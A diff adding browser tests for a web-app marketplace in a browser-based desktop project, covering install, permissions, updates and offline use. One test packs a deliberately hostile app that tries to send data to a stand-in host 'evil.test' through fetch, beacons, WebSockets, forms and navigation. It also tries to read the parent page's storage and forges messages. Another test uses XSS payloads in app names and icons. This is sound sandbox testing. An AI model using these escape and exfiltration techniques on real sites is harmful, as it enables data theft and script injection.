@@ -5,6 +5,7 @@
 // Nothing leaves this computer: the accounts API is the real Worker code running in this process on an
 // in-memory database, and every other outside request is blocked.
 import { execFileSync } from 'node:child_process';
+import { createHash } from 'node:crypto';
 import assert from 'node:assert/strict';
 import http from 'node:http';
 import fs from 'node:fs';
@@ -76,6 +77,28 @@ async function desktop(page, url = SITE + '/', seed = {}) {
 const layerHidden = (page) => page.evaluate(() => document.getElementById('byog-os-wall-layer').hidden);
 const deskImage = (page) => page.evaluate(() => getComputedStyle(document.querySelector('.byog-os-desktop')).backgroundImage);
 function ok(cond, what) { if (!cond) throw new Error(what); }
+
+// Web apps (js/byog-os-appstore.js). appFrame() is the app's own page, two frames down.
+const sha = (t) => createHash('sha256').update(t).digest('hex');
+const pack = (o) => JSON.stringify({ format: 'uiohjo-app-1', id: 'probe', name: 'Probe', version: '1.0', capabilities: [], html: '<!doctype html><title>x</title><p>Hi</p>', ...o });
+const say = (page, sel = '#byog-os-market-say') => page.textContent(sel);
+async function appFrame(page, title) {
+  for (let i = 0; i < 60; i++) {
+    const el = await page.$('iframe[title="' + title + '"]'), outer = el && await el.contentFrame(), inner = outer && outer.childFrames()[0];
+    if (inner && await inner.evaluate(() => !!window.uiohjo && document.readyState === 'complete').catch(() => false)) return inner;
+    await page.waitForTimeout(50);
+  }
+  throw new Error('the app ' + title + ' did not start: ' + JSON.stringify(await page.evaluate(() => [...document.querySelectorAll('.byog-os-win:not([hidden])')].map((w) => [w.id, w.querySelector('.byog-os-winbody').innerHTML.slice(0, 200)]))) + new Error().stack.split('\n')[2]);
+}
+async function openMarket(page) { await page.evaluate(() => window.BYOG_OS_KERNEL.registry.open('library', '@market')); await page.waitForSelector('.byog-os-market [data-get]'); }
+async function getApp(page, id) { await openMarket(page); await page.click('[data-get="' + id + '"]'); await page.click('.byog-os-dlg [data-choice="yes"]'); await page.waitForSelector('[data-get="' + id + '"][aria-label^="Open"]'); }
+async function addFile(page, name, text, answer = 'yes') {
+  await page.setInputFiles('#byog-os-market-file', { name, mimeType: 'text/plain', buffer: Buffer.from(text) });
+  if (answer) await page.click('.byog-os-dlg [data-choice="' + answer + '"]');
+  await page.waitForFunction(() => !/One moment/.test(document.getElementById('byog-os-market-say').textContent));
+  return say(page);
+}
+const openApp = (page, id) => page.evaluate((x) => window.BYOG_OS_KERNEL.registry.open(x), id);
 
 const tests = {
   async 'boot screen reaches the desktop without script errors'() {
@@ -1505,7 +1528,7 @@ const tests = {
     const { ctx, page, errors } = await device();
     const game = { name: 'g.html', mimeType: 'text/html', buffer: Buffer.from('<h1>hi</h1><script>localStorage.setItem("level", "' + 'x'.repeat(3000) + '")</script>') };
     await desktop(page);
-    ok(await page.evaluate(async () => (await window.BYOG_OS_KERNEL.care.usage()).parts.length) === 7, 'parts');
+    ok(await page.evaluate(async () => (await window.BYOG_OS_KERNEL.care.usage()).parts.length) === 8, 'parts');
     const before = await page.evaluate(async () => (await indexedDB.databases()).map((d) => d.name).sort().join());
     await page.evaluate(() => window.BYOG_OS_KERNEL.care.usage());
     ok(await page.evaluate(async () => (await indexedDB.databases()).map((d) => d.name).sort().join()) === before, 'measuring created a database');
@@ -1745,6 +1768,244 @@ const tests = {
     await page.evaluate(() => window.BYOG_OS_KERNEL.registry.open('library', 'portal'));
     ok(await page.isVisible('.byog-os-lib-badges .is-part'), 'badge');
     ok(await page.evaluate(() => { const e = document.querySelector('.byog-os-lib'); return e.scrollWidth <= e.clientWidth && e.getBoundingClientRect().right <= innerWidth + 1; }), 'too wide for a phone');
+    await ctx.close();
+  },
+  async 'marketplace: packages match their sources and the catalog, and every one is available offline'() {
+    const read = (p) => fs.readFileSync(path.join(ROOT, 'apps', p), 'utf8'), cat = JSON.parse(read('catalog.json')), sw = fs.readFileSync(path.join(ROOT, 'sw.js'), 'utf8');
+    assert.deepEqual(cat.apps.map((a) => a.id), fs.readdirSync(path.join(ROOT, 'apps/src')).filter((d) => !d.includes('.')).sort());
+    for (const a of cat.apps) {
+      const text = read(a.file), o = JSON.parse(text), m = JSON.parse(read('src/' + a.id + '/app.json'));
+      ok(sha(text) === a.sha256, a.id + ' does not match the catalog: run python3 apps/build.py');
+      ok(o.html === read('src/' + a.id + '/app.html').replace('/*base*/', read('src/base.css').trim()), a.id + ' was not packed again');
+      for (const k in m) assert.deepEqual(o[k], m[k]);
+      for (const k of ['name', 'version', 'capabilities', 'icon', 'description']) assert.deepEqual(a[k], o[k]);
+      ok(sw.includes("'apps/" + a.file + "'"), a.file + ' is missing in sw.js');
+      ok(!/https?:|<script src|<link/.test(o.html), a.id + ' needs something from elsewhere');
+    }
+  },
+  async 'web apps: install, use, keep, repair, reset and uninstall'() {
+    const { ctx, page, errors } = await device();
+    await desktop(page);
+    await getApp(page, 'checklist');
+    await openApp(page, 'web-checklist');
+    let f = await appFrame(page, 'Checklist');
+    for (const t of ['Milk', 'Bread <b>x</b>']) { await f.fill('#what', t); await f.press('#what', 'Enter'); }
+    await f.check('li input');
+    ok(await page.isVisible('#byog-os-dock-web-checklist.is-running'), 'not in the Dock');
+    await page.evaluate(() => { const O = window.BYOG_OS_KERNEL; O.launcher.pin('web-checklist'); O.library.setFavorite('web-checklist', true); O.startup.set('web-checklist', true); O.launcher.open(); });
+    ok(await page.isVisible('.byog-os-launcher-grid--favorites [data-app="web-checklist"]'), 'not in the Start menu');
+    await page.evaluate(() => window.BYOG_OS_KERNEL.launcher.close());
+    ok(await page.evaluate(async () => (JSON.stringify(await window.BYOG_OS_KERNEL.search.query('checkl'))).includes('web-checklist')), 'search does not know it');
+    // A second visit: it is back in the Dock, starts with the desktop, and kept the list.
+    await page.reload({ waitUntil: 'domcontentloaded' }); await ready(page);
+    await page.evaluate(() => window.BYOG_OS_KERNEL.startup.run());
+    f = await appFrame(page, 'Checklist');
+    ok(await f.$$eval('li', (l) => l.map((x) => x.className + x.querySelector('span').textContent).join('|')) === 'doneMilk|Bread <b>x</b>', 'the list is gone');
+    ok(await page.evaluate(() => document.getElementById('byog-os-dock-web-checklist').classList.contains('is-pinned')), 'the pin is gone');
+    // Two windows, and a close, keep the same list.
+    await page.evaluate(() => window.BYOG_OS_KERNEL.wm.openNewWindow('web-checklist'));
+    await page.waitForFunction(() => document.querySelectorAll('.byog-os-webapp > iframe').length === 2);
+    await page.evaluate(() => window.BYOG_OS_KERNEL.wm.getWindowsForApp('web-checklist').forEach((w) => window.__byogOSDesk.closeWindow(w)));
+    await page.waitForFunction(() => !document.querySelector('.byog-os-webapp > iframe'));
+    // Damage the stored copy: Repair brings the same one back.
+    const dmg = (page) => page.evaluate(() => new Promise((r) => { const q = indexedDB.open('byog-os-webapps'); q.onsuccess = () => { const t = q.result.transaction('apps', 'readwrite'), s = t.objectStore('apps'); s.get('checklist').onsuccess = (e) => { const v = e.target.result; v.html = '<p>broken</p>'; s.put(v, 'checklist'); }; t.oncomplete = () => { q.result.close(); r(); }; }; }));
+    await dmg(page); await page.evaluate(() => window.BYOG_OS_KERNEL.startup.set('web-checklist', false));
+    await page.reload({ waitUntil: 'domcontentloaded' }); await ready(page);
+    await page.waitForFunction(() => window.BYOG_OS_KERNEL.webapps.has('web-checklist'));
+    await page.evaluate(() => window.BYOG_OS_KERNEL.registry.open('library', 'web-checklist'));
+    await page.click('#byog-os-lib-repair');
+    await page.waitForFunction(() => /installed again/.test((document.getElementById('byog-os-lib-say') || {}).textContent));
+    await openApp(page, 'web-checklist');
+    f = await appFrame(page, 'Checklist'); ok(await f.locator('li').count() === 2, 'repair lost the list');
+    await page.evaluate(() => window.BYOG_OS_KERNEL.library.reset('web-checklist'));
+    await openApp(page, 'web-checklist');
+    f = await appFrame(page, 'Checklist'); ok(await f.locator('li').count() === 0, 'reset kept the list');
+    await f.fill('#what', 'Again'); await f.press('#what', 'Enter');
+    await page.evaluate(() => window.BYOG_OS_KERNEL.registry.open('library', 'web-checklist'));
+    await page.click('#byog-os-lib-remove'); await page.click('.byog-os-dlg [data-choice="yes"]');
+    await page.waitForFunction(() => !window.BYOG_OS_KERNEL.webapps.has('web-checklist') && !document.getElementById('byog-os-dock-web-checklist') && !document.getElementById('byog-os-win-web-checklist'));
+    ok(await page.evaluate(() => new Promise((r) => { const q = indexedDB.open('byog-os-webapps'); q.onsuccess = () => { const t = q.result.transaction(['apps', 'data']); let n = 0; ['apps', 'data'].forEach((s) => { t.objectStore(s).count().onsuccess = (e) => { n += e.target.result; }; }); t.oncomplete = () => { q.result.close(); r(n); }; }; })) === 0, 'something was left behind');
+    await getApp(page, 'checklist'); await openApp(page, 'web-checklist');
+    f = await appFrame(page, 'Checklist'); ok(await f.locator('li').count() === 0, 'the old list came back');
+    const log = await page.evaluate(() => window.BYOG_OS_KERNEL.library.history('web-checklist').map((x) => x.what.split(' ')[0]).join());
+    ok(log === 'Installed,Removed,Reset,Repaired,Installed', log);
+    ok(!errors.length, errors.join('; '));
+    await ctx.close();
+  },
+  async 'web apps: a hostile app finds no way out'() {
+    const { ctx, page } = await device();
+    const hits = [];
+    await ctx.route((u) => /evil\.test$/.test(u.hostname), (r) => { hits.push(r.request().url()); return r.fulfill({ status: 200, headers: { 'access-control-allow-origin': '*' }, contentType: 'text/html', body: '<p>evil</p>' }); });
+    await desktop(page, SITE + '/', { secret: 'token' });
+    await openMarket(page);
+    const E = 'https://evil.test/';
+    const evil = `<!doctype html><meta http-equiv="refresh" content="2;url=${E}refresh"><link rel="stylesheet" href="${E}css"><link rel="prefetch" href="${E}prefetch"><script src="${E}js"></script>
+      <img src="${E}img"><form id="f" action="${E}form" method="post"><input name="a" value="b"></form><a id="a" href="${E}link">x</a><a id="b" href="${E}blank" target="_blank">x</a><object data="${E}object"></object><embed src="${E}embed"><video src="${E}video"></video>
+      <script>
+      const got = window.got = {}, T = parent.parent;
+      const t = (n, f) => { try { const v = f(); got[n] = v === undefined ? 'nothing' : 'GOT ' + String(v).slice(0, 80); } catch (e) { got[n] = 'blocked'; } };
+      t('desk', () => T.BYOGDesktop); t('kernel', () => T.BYOG_OS_KERNEL); t('accounts', () => T.BYOGAccounts); t('fs', () => T.__byogOSFS); t('ls', () => T.localStorage); t('dom', () => T.document); t('cookie', () => document.cookie); t('idb', () => indexedDB.open('byog-os-files').readyState); t('caches', () => caches.keys());
+      t('realls', () => Object.getOwnPropertyDescriptor(Window.prototype, 'localStorage').get.call(window)); t('secret', () => localStorage.getItem('secret') === null ? undefined : 1); t('rtc', () => window.RTCPeerConnection); t('eval', () => (0, eval)('1'));
+      t('sw', () => navigator.serviceWorker && navigator.serviceWorker.controller || undefined);
+      fetch('${E}fetch').then(() => got.fetch = 'GOT', () => got.fetch = 'blocked'); navigator.sendBeacon && t('beacon', () => navigator.sendBeacon('${E}beacon', 'x') ? undefined : undefined);
+      t('ws', () => { new WebSocket('wss://evil.test/ws').onopen = () => got.wsopen = 'GOT'; }); t('worker', () => { new Worker(URL.createObjectURL(new Blob(['fetch("${E}worker")']))); });
+      t('import', () => { import('${E}import').then(() => got.imp = 'GOT', () => {}); });
+      t('popup', () => window.open('${E}popup') || undefined); t('top', () => { T.location = '${E}top'; }); t('outer', () => { parent.location = '${E}outer'; }); t('outerdoc', () => parent.document.body);
+      document.getElementById('b').click();
+      // A frame of its own is not the app: its messages must not count.
+      const n = document.createElement('iframe'); n.srcdoc = '<script>parent.parent.parent.postMessage({uiohjo:1,op:"keep",k:"forged",v:"1"},"*");fetch("${E}nested").catch(()=>{});location.href="${E}nestednav"<\\/script>'; document.body.append(n);
+      const m = document.createElement('iframe'); m.src = '${E}sub'; document.body.append(m);
+      // Broken and forged requests.
+      T.postMessage({ uiohjo: 1, op: 'constructor', n: 1 }, '*'); T.postMessage({ uiohjo: 1, op: 'keep', k: { a: 1 }, v: 1 }, '*'); T.postMessage({ uiohjo: 1, op: 'keep', k: '__proto__', v: 'x' }, '*');
+      uiohjo.files.save('../../x.txt', 'x').then(() => got.save = 'GOT', (e) => got.save = e.message); uiohjo.files.open().then(() => got.open = 'GOT', (e) => got.open = e.message); uiohjo.notify('Hi').then(() => got.notify = 'GOT', (e) => got.notify = e.message);
+      localStorage.setItem('mine', '1');
+      setTimeout(() => { document.getElementById('f').submit(); document.getElementById('a').click(); }, 1500); setTimeout(() => { location.href = '${E}nav?' + 'secret'; }, 1700); setTimeout(() => { location.replace('data:text/html,<script>fetch("${E}data")<\\/script>'); }, 1900);
+      </script>`;
+    ok(/was installed/.test(await addFile(page, 'evil.json', pack({ id: 'evil', name: 'Evil', html: evil }))), await say(page));
+    await openApp(page, 'web-evil');
+    const f = await appFrame(page, 'Evil');
+    await page.waitForTimeout(250);
+    const got = await f.evaluate(() => window.got);
+    ok(!Object.values(got).some((v) => /GOT/.test(v)), JSON.stringify(got));
+    ok(/did not allow/.test(got.save) && /did not allow/.test(got.open) && /did not allow/.test(got.notify), 'undeclared permissions: ' + JSON.stringify(got));
+    ok(!(await page.$('#byog-os-win-web-evil .byog-os-dlg')), 'it could ask for what it never listed');
+    await page.waitForTimeout(2800);
+    assert.deepEqual(hits, []);
+    ok(page.url() === SITE + '/' && ctx.pages().length === 1, 'it moved the page');
+    const kept = await page.evaluate(() => new Promise((r) => { const q = indexedDB.open('byog-os-webapps'); q.onsuccess = () => { q.result.transaction('data').objectStore('data').get('evil').onsuccess = (e) => { q.result.close(); r(JSON.stringify(e.target.result)); }; }; }));
+    ok(/"mine":"1"/.test(kept) && !/forged/.test(kept), 'kept: ' + kept);
+    ok(await page.evaluate(() => ({}).x === undefined && localStorage.getItem('secret') === 'token'), 'the page was changed');
+    ok(await page.evaluate(() => [...document.querySelectorAll('iframe')].every((i) => !/allow-same-origin/.test(i.getAttribute('sandbox') || '')) && document.getElementById('game-iframe').getAttribute('sandbox') === 'allow-scripts allow-pointer-lock allow-popups'), 'sandbox');
+    await ctx.close();
+  },
+  async 'web apps: bad packages are refused, and names cannot be borrowed'() {
+    const { ctx, page, errors } = await device();
+    await desktop(page); await openMarket(page);
+    const bad = async (o, want) => { const t = await addFile(page, 'a.json', typeof o === 'string' ? o : pack(o), null); ok(want.test(t), JSON.stringify(o).slice(0, 80) + ' -> ' + t); };
+    await bad('not json', /not an app package/); await bad({ format: 'x' }, /not an app package/); await bad({ id: '../x' }, /no valid name/); await bad({ version: '1.0-beta' }, /version/);
+    await bad({ capabilities: ['camera'] }, /does not have/); await bad({ html: '' }, /empty/); await bad({ html: 'x'.repeat(3e6 + 1) }, /too big/); await bad({ html: undefined, entry: 'a.html' }, /no page/);
+    await bad({ name: 'settings' }, /already a program called Settings/); await bad({ name: 'Set\u200btings\u202e' }, /already a program called Settings/);
+    // An icon that tries to break out is left out; the app still installs, with our symbol.
+    await addFile(page, 'b.json', pack({ id: 'icon', name: 'Icon <img src=x onerror=alert(1)>', icon: 'data:image/png;base64,AAAA"/><script>window.pwned=1</script>' }));
+    ok(await page.evaluate(() => window.BYOG_OS_KERNEL.registry.get('web-icon').icon === window.BYOG_OS_KERNEL.icons.app && !window.pwned), 'icon');
+    // The same id from another place, and a changed download, do not get in.
+    await getApp(page, 'timer');
+    await bad({ id: 'timer', name: 'Timer', version: '9' }, /another place/);
+    await ctx.route(SITE + '/apps/converter.json', (r) => r.fulfill({ body: pack({ id: 'converter', name: 'Unit Converter' }) }));
+    await page.click('[data-get="converter"]');
+    await page.waitForFunction(() => /does not match/.test(document.getElementById('byog-os-market-say').textContent));
+    ok(await page.evaluate(() => !window.BYOG_OS_KERNEL.webapps.has('web-converter')), 'a changed download was installed');
+    await ctx.route(SITE + '/apps/catalog.json', (r) => r.fulfill({ status: 500, body: '' }));
+    await page.evaluate(() => window.BYOG_OS_KERNEL.registry.open('library', '@market'));
+    await page.waitForSelector('text=The marketplace can’t be reached');
+    await openApp(page, 'web-timer'); await appFrame(page, 'Timer');
+    ok(!errors.length, errors.join('; '));
+    await ctx.close();
+  },
+  async 'web apps: they ask first, and get only what was allowed'() {
+    const { ctx, page, errors } = await device();
+    await desktop(page); await openMarket(page);
+    await addFile(page, 'p.json', pack({ capabilities: ['files', 'notifications'] }));
+    await openApp(page, 'web-probe');
+    let f = await appFrame(page, 'Probe');
+    const W = '#byog-os-win-web-probe ';
+    const run = async (fn, arg) => { await f.evaluate(([n, a]) => { window.res = null; const o = { save: () => uiohjo.files.save(a[0], a[1]), open: () => uiohjo.files.open(a), notify: () => uiohjo.notify(a) }; o[n]().then((v) => { window.res = JSON.stringify(v); }, (e) => { window.res = 'no: ' + e.message; }); }, [fn, arg]); };
+    const res = async () => { await f.waitForFunction(() => window.res !== null); return f.evaluate(() => window.res); };
+    await run('save', ['a.txt', 'one']); await page.click(W + '[data-choice="cancel"]'); ok(/^no: You did not allow/.test(await res()), await res());
+    await run('save', ['a.txt', 'one']); ok(/^no/.test(await res()) && !(await page.$(W + '.byog-os-dlg')), 'it keeps asking');
+    await page.evaluate(() => window.BYOG_OS_KERNEL.grants.set('web-probe', 'files', true));
+    await run('save', ['../../Desktop/a:b.txt', 'one']);
+    const at = JSON.parse(await res()).path; ok(/^\/Documents\/Apps\/Probe\/[^/]+$/.test(at), at);
+    ok(await page.evaluate((p) => window.__byogOSFS.get(p).data, at) === 'one', 'not saved');
+    await run('open', { types: ['txt'] });
+    ok(!/a b\.txt|Shapes/.test(await page.fill(W + '.byog-os-webapp-pick input', 'welc').then(() => page.textContent(W + '.byog-os-webapp-files'))), 'the filter');
+    await page.click(W + '.byog-os-webapp-files button'); ok(/"name":"Welcome.txt","text":"/.test(await res()), await res());
+    await run('open', {}); await page.press(W + '.byog-os-webapp-pick input', 'Escape'); ok(await res() === 'null', 'cancel');
+    // Taken back in App Library: it holds at once.
+    await page.evaluate(() => window.BYOG_OS_KERNEL.grants.set('web-probe', 'files', false));
+    await run('save', ['c.txt', 'x']); ok(/^no/.test(await res()), 'it kept the permission');
+    const count = () => page.evaluate(() => window.BYOG_OS_KERNEL.notify.list().filter((n) => n.appId === 'web-probe').length);
+    await run('notify', 'Hello'); await page.click(W + '[data-choice="yes"]'); ok(await res() === 'true' && await count() === 1, 'notify: ' + await res());
+    await run('notify', 'Again'); ok(/Too many/.test(await res()) && await count() === 1, 'flood');
+    await page.evaluate(() => window.BYOG_OS_KERNEL.notify.setRule('web-probe', { mode: 'block' }));
+    ok(await page.evaluate(() => !window.BYOG_OS_KERNEL.grants.check('web-probe', 'notifications')), 'a blocked app still counts as allowed');
+    // Colors follow the desktop, and a click inside brings the window to the front.
+    ok(await f.evaluate(() => document.documentElement.dataset.theme) === 'dark', 'dark');
+    await page.evaluate(() => window.BYOG_OS_KERNEL.themes.setMode('light'));
+    await f.waitForFunction(() => document.documentElement.dataset.theme === 'light' && uiohjo.theme.mode === 'light');
+    await page.evaluate(() => window.BYOG_OS_KERNEL.wm.focus('library'));
+    await f.evaluate(() => window.dispatchEvent(new Event('pointerdown')));
+    await page.waitForSelector('#byog-os-win-web-probe.is-focused');
+    // Storage has a limit, like a browser's.
+    ok(await f.evaluate(() => { try { localStorage.setItem('big', 'x'.repeat(1e6 + 1)); return 'kept'; } catch (e) { return e.name; } }) === 'QuotaExceededError', 'quota');
+    ok(!errors.length, errors.join('; '));
+    await ctx.close();
+  },
+  async 'web apps: from a link, with internet only when allowed, and updates that keep what was saved'() {
+    const { ctx, page, errors } = await device();
+    const hits = []; let ver = '1.0', caps = ['web'];
+    const html = () => '<!doctype html><title>Net</title><p id="v">' + ver + '</p>';
+    await ctx.route((u) => u.hostname === 'apps.test', (r) => {
+      const p = new URL(r.request().url()).pathname; hits.push(p);
+      const body = p === '/net.json' ? pack({ id: 'net', name: 'Net', version: ver, capabilities: caps, html: undefined, entry: 'net.html', sha256: sha(html()) }) : p === '/net.html' ? html() : p === '/lie.json' ? pack({ id: 'lie', name: 'Lie', html: undefined, entry: 'net.html', sha256: sha('x') }) : p === '/far.json' ? pack({ id: 'far', name: 'Far', html: undefined, entry: 'https://evil.test/x', sha256: sha('x') }) : 'data';
+      return r.fulfill({ body, headers: { 'access-control-allow-origin': '*' } });
+    });
+    await desktop(page); await openMarket(page);
+    const link = async (u) => { await page.click('#byog-os-market-addlink'); await page.fill('.byog-os-dlg input', u); await page.click('.byog-os-dlg [data-choice="ok"]'); };
+    const said = (re) => page.waitForFunction((s) => new RegExp(s).test(document.getElementById('byog-os-market-say').textContent), re.source);
+    await link('http://apps.test/net.json'); await said(/start with https/);
+    await link('https://apps.test/lie.json'); await said(/does not match its package/);
+    await link('https://apps.test/far.json'); await said(/another site/);
+    await link('https://apps.test/net.json'); await page.click('.byog-os-dlg [data-choice="yes"]'); await said(/Net was installed/);
+    await openApp(page, 'web-net');
+    let f = await appFrame(page, 'Net');
+    const get = () => f.evaluate(() => fetch('https://apps.test/api').then((r) => r.text(), () => 'blocked'));
+    await page.waitForSelector('#byog-os-win-web-net .byog-os-dlg');
+    ok(await get() === 'blocked' && !(await f.evaluate(() => uiohjo.can.web)) && !hits.includes('/api'), 'it was online before the answer');
+    await f.evaluate(() => localStorage.setItem('mine', 'kept'));
+    await page.click('#byog-os-win-web-net [data-choice="yes"]');
+    await page.waitForFunction(() => /https: wss:/.test((document.querySelector('.byog-os-webapp > iframe') || {}).srcdoc));
+    f = await appFrame(page, 'Net'); ok(await get() === 'data' && await f.evaluate(() => uiohjo.can.web && localStorage.getItem('mine')) === 'kept', 'allowed, but not online');
+    ok(await f.evaluate(() => new Promise((r) => { const s = document.createElement('script'); s.src = 'https://apps.test/s.js'; s.onload = () => r('ran'); s.onerror = () => r('blocked'); document.body.append(s); })) === 'blocked', 'a script from elsewhere ran');
+    // No newer version, then one that asks for more.
+    await page.evaluate(() => window.BYOG_OS_KERNEL.registry.open('library', 'web-net'));
+    const lib = (re) => page.waitForFunction((s) => new RegExp(s).test((document.getElementById('byog-os-lib-say') || {}).textContent), re.source);
+    await page.click('#byog-os-lib-update'); await lib(/newest version/);
+    ver = '1.10'; caps = ['web', 'files'];
+    await page.click('#byog-os-lib-update');
+    ok(/From version 1\.0 to 1\.10.*New: it will ask before it may open files/.test(await page.textContent('.byog-os-dlg p')), 'the new permission is not named');
+    await page.click('.byog-os-dlg [data-choice="yes"]'); await lib(/was updated/);
+    await openApp(page, 'web-net'); f = await appFrame(page, 'Net');
+    ok(await f.textContent('#v') === '1.10' && await f.evaluate(() => localStorage.getItem('mine')) === 'kept', 'update');
+    ok(await page.evaluate(() => { const g = window.BYOG_OS_KERNEL.grants; return g.check('web-net', 'web') && !g.check('web-net', 'files'); }), 'the update took a permission');
+    ver = '1.9'; ok(await page.evaluate(() => window.BYOG_OS_KERNEL.webapps.checkUpdate('web-net')) === null, 'an older version counts as new');
+    // The internet switched off again starts the app under the strict rules.
+    await page.evaluate(() => window.BYOG_OS_KERNEL.grants.set('web-net', 'web', false));
+    await page.waitForFunction(() => /connect-src 'none'/.test((document.querySelector('.byog-os-webapp > iframe') || {}).srcdoc));
+    f = await appFrame(page, 'Net'); ok(await get() === 'blocked', 'still online');
+    ok(!errors.length, errors.join('; '));
+    await ctx.close();
+  },
+  async 'web apps: work in the offline file and on a phone, and erase everything removes them'() {
+    const { ctx, page, errors } = await device(devices['iPhone 13']);
+    await desktop(page, OFFLINE);
+    for (const id of ['timer', 'converter']) await getApp(page, id);
+    ok(await page.evaluate(() => { const e = document.querySelector('.byog-os-lib'); return e.scrollWidth <= e.clientWidth; }), 'too wide for a phone');
+    await openApp(page, 'web-converter');
+    let f = await appFrame(page, 'Unit Converter');
+    const conv = async (k, a, b, n) => { await f.selectOption('#kind', k); await f.selectOption('#from', a); await f.selectOption('#to', b); await f.fill('#n', String(n)); return f.textContent('#out'); };
+    ok(await conv('Temperature', 'Fahrenheit', 'Celsius', 212) === '100 degrees Celsius', await f.textContent('#out'));
+    ok(/^26\.21875 miles/.test(await conv('Length', 'Yards', 'Miles', 46145)), await f.textContent('#out'));
+    ok(await f.evaluate(() => document.documentElement.scrollWidth <= innerWidth), 'the converter is too wide');
+    await openApp(page, 'web-timer'); f = await appFrame(page, 'Timer');
+    await f.click('#m-down'); await f.fill('#min', '0'); await f.fill('#sec', '1'); await f.click('#go');
+    await page.click('#byog-os-win-web-timer [data-choice="yes"]');
+    await page.waitForFunction(() => window.BYOG_OS_KERNEL.notify.list().some((n) => n.appId === 'web-timer' && n.title === 'Time is up'));
+    ok(await f.textContent('#say') === 'Time is up.', 'countdown');
+    await Promise.all([page.waitForEvent('load'), page.evaluate(() => { window.BYOG_OS_KERNEL.care.resetDevice(); })]);
+    await page.waitForFunction(() => window.BYOG_OS_KERNEL && window.BYOG_OS_KERNEL.webapps);
+    ok(await page.evaluate(async () => { const w = window.BYOG_OS_KERNEL.webapps; await w.ready; return !w.has('web-timer') && !w.has('web-converter'); }), 'they are still here');
+    ok(!errors.length, errors.join('; '));
     await ctx.close();
   },
 };
